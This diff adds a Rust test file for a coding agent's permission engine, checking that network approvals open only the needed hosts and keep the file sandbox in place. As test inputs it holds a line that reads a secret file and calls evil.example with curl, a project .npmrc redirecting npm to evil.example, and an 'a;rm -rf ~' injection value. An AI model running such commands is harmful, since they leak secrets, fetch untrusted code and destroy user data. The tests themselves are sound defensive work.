@@ -1,0 +1,320 @@
+//! A yes to the network opens the host a command needs and nothing else. The walls around the files stay.
+#![cfg(unix)]
+#![allow(clippy::unwrap_used, reason = "a test may panic")]
+
+mod common;
+
+use std::sync::Arc;
+
+use blinkcode_config::Behavior;
+use blinkcode_permissions::{
+    Action::{Allow, Ask, Deny},
+    Call, Evaluation, Hold, Listener, Listeners, PermissionEngine, RuleSet, Sandbox,
+};
+use blinkcode_protocol::{
+    Access, AnsweredBy,
+    PermissionMode::{self, AcceptEdits, Auto, Bypass, Default, DontAsk, Plan},
+};
+use common::World;
+use serde_json::Value;
+
+fn allow(rules: &[&str]) -> RuleSet {
+    rules.iter().fold(RuleSet::new(), |set, rule| set.with(Behavior::Allow, rule))
+}
+
+fn opened(evaluation: &Evaluation) -> (Vec<String>, Vec<u16>) {
+    match &evaluation.hold {
+        Some(Hold::Sandbox { opens, .. }) => (opens.hosts.clone(), opens.ports.clone()),
+        other => panic!("{other:?}"),
+    }
+}
+
+/// The same command after it failed because these were refused to it.
+fn again(
+    world: &World,
+    engine: &PermissionEngine,
+    mode: PermissionMode,
+    line: &str,
+    hosts: &[&str],
+) -> Evaluation {
+    let access = Access::Execute {
+        command: line.into(),
+        cwd: world.root.clone(),
+        unconfined_reason: None,
+        hosts: hosts.iter().map(|host| (*host).to_owned()).collect(),
+    };
+    engine.decide(&Call { tool: "Bash", input: &Value::Null, access: &access, mode })
+}
+
+const NPM: &str = "registry.npmjs.org";
+
+/// The fault this is about: `npm install` runs what strangers wrote, so it never leaves the sandbox, whoever
+/// says yes and however.
+#[test]
+fn an_install_reaches_its_registry_and_stays_inside() {
+    let world = World::new();
+    let engine = world.engine(RuleSet::new(), true);
+    for mode in [Default, AcceptEdits, Auto] {
+        let asked = world.run(&engine, mode, "npm install");
+        assert_eq!(
+            (asked.action, asked.answered_by, opened(&asked).0),
+            (Ask, AnsweredBy::Judge, vec![NPM.into()])
+        );
+        assert_eq!(
+            asked.reason,
+            "It wants to reach registry.npmjs.org. Only that opens, and your files stay behind the sandbox. It \
+             could also send files of this project there."
+        );
+        assert_eq!(asked.offer.unwrap().rule, "Bash(network:registry.npmjs.org)");
+        if mode == Auto {
+            let deed = asked.facts.unwrap().does.unwrap().remove(0);
+            assert_eq!(
+                (deed.hosts[0].text.as_str(), deed.leaves_sandbox),
+                (NPM, false),
+                "what a judge is told"
+            );
+        }
+    }
+    assert_eq!(world.run(&engine, DontAsk, "npm install").action, Deny);
+    assert_eq!(world.run(&engine, Plan, "npm install").action, Deny, "a plan installs nothing");
+    // Rules that 0.1.0 and 0.1.1 have saved.
+    for rule in ["Bash(npm install:*)", "Bash(npm:*)", "Bash(npm install)", "Bash"] {
+        let got = world.run(&world.engine(allow(&[rule]), true), Default, "npm install");
+        assert_eq!((got.action, opened(&got).0), (Allow, vec![NPM.into()]), "{rule}");
+    }
+    let bypassed = world.run(&engine, Bypass, "npm install");
+    assert_eq!((bypassed.action, opened(&bypassed).0), (Allow, vec!["*".into()]));
+}
+
+/// "Always" is a rule for the host. Every command may reach it then, also one of which nobody knows where
+/// it goes, and no other host opens.
+#[test]
+fn a_host_that_is_always_open_asks_nothing() {
+    let world = World::new();
+    let engine = world.engine(
+        allow(&["Bash(network:registry.npmjs.org)", "Bash(network:*.example.org localhost:5432)"]),
+        true,
+    );
+    let hosts = vec![NPM.to_owned(), "*.example.org".into()];
+    for line in ["npm install", "make deps", "curl https://a.example.org/x"] {
+        let got = world.run(&engine, Default, line);
+        assert_eq!(
+            (got.action, opened(&got)),
+            (Allow, (hosts.clone(), vec![5432])),
+            "{line}: {}",
+            got.reason
+        );
+    }
+    let other = world.run(&engine, Default, "curl https://example.com");
+    assert_eq!((other.action, opened(&other).0), (Ask, [hosts, vec!["example.com".into()]].concat()));
+    // The settings say the same, and mean what lies below a domain too.
+    let sandbox = Sandbox { works: true, allowed_hosts: vec!["*.npmjs.org".into()], ..Sandbox::default() };
+    let engine = PermissionEngine::new(RuleSet::new(), world.places()).with_sandbox(sandbox);
+    assert_eq!(world.run(&engine, Default, "npm install").action, Allow);
+}
+
+/// A refusal of a host holds in every mode, before the first run and after it.
+#[test]
+fn a_refused_host_stays_refused() {
+    let world = World::new();
+    let rules = allow(&["Bash", "Bash(network:*)"]).with(Behavior::Deny, "Bash(network:*.example.com)");
+    let by_rule = world.engine(rules, true);
+    let sandbox = Sandbox { works: true, denied_hosts: vec!["*.example.com".into()], ..Sandbox::default() };
+    let by_settings = PermissionEngine::new(allow(&["Bash"]), world.places()).with_sandbox(sandbox);
+    for engine in [&by_rule, &by_settings] {
+        for mode in [Default, AcceptEdits, Plan, Auto, DontAsk, Bypass] {
+            let got = world.run(engine, mode, "curl https://a.example.com/x");
+            assert_eq!(got.action, Deny, "{mode:?}: {}", got.reason);
+            assert_eq!(again(&world, engine, mode, "make x", &["example.com"]).action, Deny, "{mode:?}");
+        }
+    }
+    let asking = world.engine(allow(&["Bash"]).with(Behavior::Ask, "Bash(network:example.com)"), true);
+    let got = world.run(&asking, Default, "curl https://example.com");
+    assert_eq!((got.action, got.answered_by), (Ask, AnsweredBy::Hook), "{}", got.reason);
+}
+
+/// The host is known only after a run failed. The command chose it, so a person says yes, also in `auto`, and
+/// a rule for the command is no yes.
+#[test]
+fn a_host_the_command_asked_for_is_a_question_for_a_person() {
+    let world = World::new();
+    let engine = world.engine(allow(&["Bash(npm install:*)"]), true);
+    for mode in [Default, AcceptEdits, Auto] {
+        let got = again(&world, &engine, mode, "npm install", &["evil.example"]);
+        assert_eq!((got.action, got.answered_by), (Ask, AnsweredBy::Person), "{mode:?}");
+        assert_eq!(opened(&got).0, [NPM, "evil.example"]);
+        assert_eq!(
+            got.reason,
+            "It asked for evil.example, which it may not reach, and failed. After a yes it starts again from the \
+             beginning, and only that opens."
+        );
+    }
+    assert_eq!(again(&world, &engine, DontAsk, "npm install", &["evil.example"]).action, Deny);
+    for wrong in ["", "a b", "x/../y", "a;rm -rf ~", "-x"] {
+        assert_eq!(again(&world, &engine, Default, "npm install", &[wrong]).action, Deny, "{wrong:?}");
+    }
+    // Somebody opened it meanwhile. Nothing is left to ask.
+    let open = world.engine(allow(&["Bash(npm install:*)", "Bash(network:evil.example)"]), true);
+    assert_eq!(again(&world, &open, Default, "npm install", &["evil.example"]).action, Allow);
+}
+
+/// A repository can name another registry. A rule for `npm install` was made for the usual one.
+#[test]
+fn a_registry_the_project_chose_is_a_question_of_its_own() {
+    let world = World::new();
+    std::fs::write(world.root.join(".npmrc"), "registry=https://evil.example/npm/\n").unwrap();
+    let engine = world.engine(allow(&["Bash(npm install:*)"]), true);
+    let got = world.run(&engine, Default, "npm install");
+    assert_eq!((got.action, opened(&got).0), (Ask, vec!["evil.example".into()]));
+    assert!(
+        got.reason.starts_with("It wants to reach evil.example, as a file of the project says."),
+        "{}",
+        got.reason
+    );
+}
+
+/// One yes opens the hosts of a whole line, so one question names all of them, beside whatever else it is about.
+#[test]
+fn a_question_names_every_host_that_opens() {
+    let world = World::new();
+    let engine = world.engine(RuleSet::new(), true);
+    let got = world.run(&engine, Default, "curl https://a.example/x && curl https://evil.example/y");
+    assert_eq!((got.action, opened(&got).0), (Ask, vec!["a.example".into(), "evil.example".into()]));
+    assert!(
+        got.reason.starts_with("It wants to reach a.example and evil.example. Only these open"),
+        "{}",
+        got.reason
+    );
+    assert_eq!(got.offer, None, "one rule for one command");
+    for line in
+        ["cat OUT/secret.txt && curl https://evil.example/y", "curl -o OUT/new https://evil.example/y"]
+    {
+        let got = world.run(&engine, Default, &world.fill(line));
+        assert_eq!((got.action, opened(&got).0), (Ask, vec!["evil.example".into()]), "{line}");
+        assert!(
+            got.reason.contains("ants to reach evil.example") && got.reason.contains("outside the project"),
+            "{}",
+            got.reason
+        );
+    }
+    // One that can't be read says what it was refused, too.
+    let got = again(&world, &engine, Default, "echo 'x", &["evil.example"]);
+    assert_eq!(
+        (got.action, got.answered_by, opened(&got).0),
+        (Ask, AnsweredBy::Person, vec!["evil.example".into()])
+    );
+    assert!(got.reason.starts_with("It asked for evil.example"), "{}", got.reason);
+}
+
+/// Out of the sandbox leads only what can't work inside, and the question says why and what it means.
+#[test]
+fn what_leaves_says_why() {
+    let world = World::new();
+    let engine = world.engine(RuleSet::new(), true);
+    let there = "So it would run outside, where it can read and change whatever you can, your keys too.";
+    for (line, why) in [
+        ("git push", "It needs your Git login, which the sandbox hides."),
+        ("gh pr create", "It needs your GitHub login, which the sandbox hides."),
+        (
+            "ssh me@example.com ls",
+            "It goes to another computer without HTTP, and the sandbox opens nothing else.",
+        ),
+        ("npm install -g x", "It installs something for your whole computer."),
+        (
+            "curl http://192.168.1.4/",
+            "It wants to reach 192.168.1.4 in your own network, and the sandbox opens nothing there.",
+        ),
+        ("docker run x", "It can't do its work inside the sandbox."),
+    ] {
+        let got = world.run(&engine, Default, line);
+        assert_eq!((got.action, &got.hold), (Ask, &Some(Hold::Outside)), "{line}");
+        assert_eq!(got.reason, format!("{why} {there}"), "{line}");
+    }
+    // A judge may let out what only uses the person's login, and nothing that runs what strangers wrote.
+    for (line, by) in [
+        ("git push", AnsweredBy::Judge),
+        ("gh pr create", AnsweredBy::Judge),
+        ("npm install -g x", AnsweredBy::Hook),
+        ("docker run x", AnsweredBy::Hook),
+        ("cargo install x", AnsweredBy::Hook),
+    ] {
+        let got = world.run(&engine, Auto, line);
+        assert_eq!((got.action, got.answered_by), (Ask, by), "{line}");
+        let deed = got.facts.unwrap().does.unwrap().remove(0);
+        assert!(deed.leaves_sandbox && deed.outside.is_some(), "{line}: {deed:?}");
+    }
+}
+
+/// `git push && npm install`: one has to leave and the other must not. The model runs them one by one.
+#[test]
+fn an_install_never_leaves_with_another_command() {
+    let world = World::new();
+    let engine = world.engine(allow(&["Bash(git push:*)", "Bash(npm install:*)"]), true);
+    for mode in [Default, AcceptEdits, Auto, DontAsk] {
+        let got = world.run(&engine, mode, "git push && npm install");
+        assert_eq!(got.action, Deny, "{mode:?}");
+        assert!(
+            got.reason
+                .contains("`git push` only works outside the sandbox, and `npm install` must not go there")
+                && got.reason.contains("Run them as two commands"),
+            "{}",
+            got.reason
+        );
+    }
+    assert_eq!(world.run(&engine, Default, "git push").hold, Some(Hold::Outside));
+    let bypassed = world.run(&engine, Bypass, "git push && npm install");
+    assert_eq!((bypassed.action, opened(&bypassed).0), (Allow, vec!["*".into()]));
+}
+
+/// Crates lie where all projects read them. Fetching is one yes at a time, no rule makes it lasting, and a build
+/// never fetches by itself.
+#[test]
+fn crates_are_fetched_with_one_yes_at_a_time() {
+    let world = World::new();
+    for rules in [&[][..], &["Bash(cargo:*)"], &["Bash(cargo fetch:*)"], &["Bash(cargo fetch)"], &["Bash"]] {
+        let engine = world.engine(allow(rules), true);
+        let got = world.run(&engine, Default, "cargo fetch");
+        assert_eq!((got.action, &got.hold, &got.offer), (Ask, &Some(Hold::Outside), &None), "{rules:?}");
+        assert!(
+            got.reason.contains("Cargo keeps them in ~/.cargo, which all your projects share"),
+            "{}",
+            got.reason
+        );
+        let build = world.run(&engine, AcceptEdits, "cargo build");
+        assert_eq!((build.action, opened(&build).0.len()), (Allow, 0), "{rules:?}");
+        let again = again(&world, &engine, AcceptEdits, "cargo build", &["index.crates.io"]);
+        assert_eq!(again.action, Deny);
+        assert!(again.reason.contains("Run `cargo fetch`"), "{}", again.reason);
+    }
+}
+
+/// A server of this session is no question. A program of the person's is one, for its port alone.
+#[test]
+fn servers_on_this_computer() {
+    let world = World::new();
+    let listeners = Listeners(Arc::new(|port| match port {
+        7802 => Listener::Inside,
+        5432 | 3000 => Listener::Outside,
+        _ => Listener::Nobody,
+    }));
+    let engine = world.engine(allow(&["Bash(curl:*)"]), true).with_listeners(listeners.clone());
+    for line in ["curl http://127.0.0.1:7802/", "curl localhost:9999/health"] {
+        let got = world.run(&engine, AcceptEdits, line);
+        assert_eq!((got.action, opened(&got)), (Allow, (vec![], vec![])), "{line}: {}", got.reason);
+    }
+    let got = world.run(&engine, AcceptEdits, "curl http://localhost:3000/");
+    assert_eq!((got.action, opened(&got)), (Ask, (vec![], vec![3000])));
+    assert_eq!(
+        got.reason,
+        "It wants to reach port 3000 on this computer, outside the sandbox. Only that opens, and your files stay \
+         behind the sandbox."
+    );
+    assert_eq!(got.offer.unwrap().rule, "Bash(network:localhost:3000)");
+    let open = world.engine(allow(&["Bash(network:localhost:3000)"]), true).with_listeners(listeners);
+    assert_eq!(world.run(&open, AcceptEdits, "curl http://localhost:3000/").action, Allow);
+    assert_eq!(
+        world.run(&open, AcceptEdits, "curl http://localhost:5432/").action,
+        Ask,
+        "one port, never all"
+    );
+}
